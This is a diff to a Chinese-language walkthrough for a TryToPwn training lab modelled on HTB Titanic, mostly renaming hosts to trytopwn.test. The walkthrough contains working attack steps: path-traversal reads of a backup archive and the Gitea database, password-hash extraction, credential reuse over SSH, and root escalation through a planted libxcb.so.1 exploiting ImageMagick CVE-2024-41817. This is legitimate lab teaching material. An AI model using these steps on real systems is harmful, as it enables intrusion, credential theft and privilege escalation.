@@ -4,23 +4,20 @@
 
 ## 原题与 TTP 扩展范围
 
-Titanic 是一台 HTB Linux / Easy 靶机。TryToPwn 使用单个 Ubuntu 22.04 Docker 目标复现预订业务、开发用 Gitea、SSH 用户访问和 ImageMagick AppImage 本地提权路径。靶机没有特权容器、Docker Socket、宿主机挂载或容器逃逸环节。
+Titanic 是 TryToPwn 的邮轮预订与开发运维安全评估 Lab。单个 Ubuntu 22.04 Docker 目标提供预订业务、开发用 Gitea、SSH 用户访问和 ImageMagick AppImage 本地提权路径；不涉及特权容器、Docker Socket、宿主机挂载或容器逃逸。
 
 公开入口：
 
-- `titanic.htb`：邮轮预订应用，HTTP TCP/80
-- `dev.titanic.htb`：开发用 Gitea，仍通过 Apache TCP/80 的独立 VHost 访问
+- `titanic.trytopwn.test`：邮轮预订应用，HTTP TCP/80
+- `dev.titanic.trytopwn.test`：开发用 Gitea，仍通过 Apache TCP/80 的独立 VHost 访问
 - SSH：TCP/22，凭据恢复后登录 `developer`
 
 Ubuntu 22.04 是基于服务版本指纹及公开资料确定的复现基线。原机的 `/etc/os-release` 未独立取回，因此不声称发行版镜像逐字节一致。原始 Flask 源码仓库当前无法独立下载；预订应用依据公开源码片段和观察到的业务行为重建。Gitea 使用官方 1.22.1 二进制和真实 SQLite 数据库；MySQL Compose 文件仅保留为公开仓库内容，不启动 MySQL 守护进程，因为实际攻击链读取的是 Gitea SQLite。
 
-**原始 HTB Titanic 只有 User 与 Root 两个已证实的 Flag 边界。TryToPwn 0.2.0 保留原有两枚 Flag 的值和攻击路径，并增加两个明确标注为 TTP 教学扩展的目标：预订运营档案与 Gitea 私有运维仓库。新增目标不是对原题内容的归因，也不是独立的静态 Flag 接口。**
+**Release 0.1.0 包含 User 与 Root 两个基线 Flag。TryToPwn 0.2.0 保留这两枚 Flag 的值和攻击路径，并增加两个明确标注的教学目标：预订运营档案与 Gitea 私有运维仓库。新增目标不是独立的静态 Flag 接口。**
 
 ## 参考资料
 
-- [Hack The Box — Titanic](https://www.hackthebox.com/machines/titanic)
-- [Xan — HTB Titanic](https://xanruth.github.io/posts/hackthebox-titanic/)
-- [0xJB — Titanic](https://01xjb.github.io/writeups/hackthebox/linux/easy/titanic/)
 - [ImageMagick 官方安全公告 GHSA-8rxc-922v-phg8](https://github.com/ImageMagick/ImageMagick/security/advisories/GHSA-8rxc-922v-phg8)
 - [NVD — CVE-2024-41817](https://nvd.nist.gov/vuln/detail/CVE-2024-41817)
 - [ImageMagick 7.1.1-35 AppRun 源码](https://github.com/ImageMagick/ImageMagick/blob/3b22378a23d59d7517c43b65b1822f023df357a0/app-image/AppRun)
@@ -49,8 +46,8 @@ public Gitea docker-config repository
 先访问开发用 Gitea VHost，浏览公开的 `docker-config` 仓库。仓库中除了服务 Compose 配置，还包含 `backup/booking-export.env.example`。这是内部预订对账导出的部署配置样例，其中记录了档案位置：
 
 ```sh
-$ curl -s -H 'Host: dev.titanic.htb' \
-  'http://titanic.htb/api/v1/repos/developer/docker-config/contents/backup/booking-export.env.example?ref=main' \
+$ curl -s -H 'Host: dev.titanic.trytopwn.test' \
+  'http://titanic.trytopwn.test/api/v1/repos/developer/docker-config/contents/backup/booking-export.env.example?ref=main' \
   | jq -r '.content' | base64 -d
 # Internal booking-reconciliation export configuration.
 BOOKING_ARCHIVE_PATH=/var/backups/titanic/booking-archive.json
@@ -72,7 +69,7 @@ Python 的 `os.path.join` 有一个关键语义：当后续参数是绝对路径
 
 ```sh
 $ curl --get --data-urlencode 'ticket=/var/backups/titanic/booking-archive.json' \
-  -H 'Host: titanic.htb' http://titanic.htb/download
+  -H 'Host: titanic.trytopwn.test' http://titanic.trytopwn.test/download
 ```
 
 `/var/backups/titanic/booking-archive.json` 是真实的 JSON 业务档案，不是接口根据参数拼接的模拟响应。它位于 Web 静态目录之外，目录权限为 `root:www-data 0750`，文件为 `root:www-data 0440`：Flask 的 `www-data` 服务账户可以读取它，但普通 HTTP 静态路由不会直接公开它。漏洞使玩家能够借用应用进程的文件读取权限，跨越原本的下载目录边界。
@@ -90,7 +87,7 @@ $ curl --get --data-urlencode 'ticket=/var/backups/titanic/booking-archive.json'
 ```sh
 $ curl --get --data-urlencode \
   'ticket=/home/developer/gitea/data/gitea/gitea.db' \
-  -H 'Host: titanic.htb' http://titanic.htb/download -o gitea.db
+  -H 'Host: titanic.trytopwn.test' http://titanic.trytopwn.test/download -o gitea.db
 $ file gitea.db
 gitea.db: SQLite 3.x database
 $ sqlite3 gitea.db "SELECT lower_name,passwd,salt,passwd_hash_algo FROM user WHERE lower_name='developer';"
@@ -127,12 +124,12 @@ print(digest)
 使用恢复出的凭据访问 Gitea API。匿名请求不能读取 `ops-runbook`，而开发者身份可以：
 
 ```sh
-$ curl -i -H 'Host: dev.titanic.htb' \
-  http://titanic.htb/api/v1/repos/developer/ops-runbook
+$ curl -i -H 'Host: dev.titanic.trytopwn.test' \
+  http://titanic.trytopwn.test/api/v1/repos/developer/ops-runbook
 HTTP/1.1 404 Not Found
 
-$ curl -s -u developer:<recovered-password> -H 'Host: dev.titanic.htb' \
-  http://titanic.htb/api/v1/repos/developer/ops-runbook | jq '{name,private}'
+$ curl -s -u developer:<recovered-password> -H 'Host: dev.titanic.trytopwn.test' \
+  http://titanic.trytopwn.test/api/v1/repos/developer/ops-runbook | jq '{name,private}'
 {
   "name": "ops-runbook",
   "private": true
@@ -142,8 +139,8 @@ $ curl -s -u developer:<recovered-password> -H 'Host: dev.titanic.htb' \
 继续读取私有仓库中的事件响应文档：
 
 ```sh
-$ curl -s -u developer:<recovered-password> -H 'Host: dev.titanic.htb' \
-  'http://titanic.htb/api/v1/repos/developer/ops-runbook/contents/runbooks/incident-response.md?ref=main' \
+$ curl -s -u developer:<recovered-password> -H 'Host: dev.titanic.trytopwn.test' \
+  'http://titanic.trytopwn.test/api/v1/repos/developer/ops-runbook/contents/runbooks/incident-response.md?ref=main' \
   | jq -r '.content' | base64 -d
 # Incident Response
 
@@ -163,7 +160,7 @@ Recovery reference: <Gitea Flag>
 开发者凭据不仅可用于 Gitea，也被复用于目标系统的 `developer` SSH 账户。使用恢复出的口令建立 SSH 会话：
 
 ```sh
-$ ssh developer@titanic.htb
+$ ssh developer@titanic.trytopwn.test
 developer@titanic:~$ whoami
 developer
 developer@titanic:~$ id
@@ -248,15 +245,15 @@ __attribute__((constructor)) static void retrieve_root_flag(void) {
 
 ```sh
 $ gcc -shared -fPIC -O2 -o libxcb.so.1 root-read.c
-$ scp libxcb.so.1 developer@titanic.htb:/opt/app/static/assets/images/libxcb.so.1
+$ scp libxcb.so.1 developer@titanic.trytopwn.test:/opt/app/static/assets/images/libxcb.so.1
 ```
 
 等待真实 root cron 再次执行图像处理任务，然后读取由 root 创建的证明文件：
 
 ```sh
-$ ssh developer@titanic.htb 'stat -c "%u:%g:%a" /home/developer/appimage-root-proof'
+$ ssh developer@titanic.trytopwn.test 'stat -c "%u:%g:%a" /home/developer/appimage-root-proof'
 0:0:644
-$ ssh developer@titanic.htb 'cat /home/developer/appimage-root-proof'
+$ ssh developer@titanic.trytopwn.test 'cat /home/developer/appimage-root-proof'
 ```
 
 独立玩家 E2E 以同样的玩家权限上传共享库、等待计划任务并读取证明文件；攻击端将完整内容与版本化 Release Manifest 中的 Root Flag 精确比较，测试不在日志中打印 Flag 值。测试完成后，攻击端删除上传的共享库和证明文件，避免残留载荷影响后续计划任务。
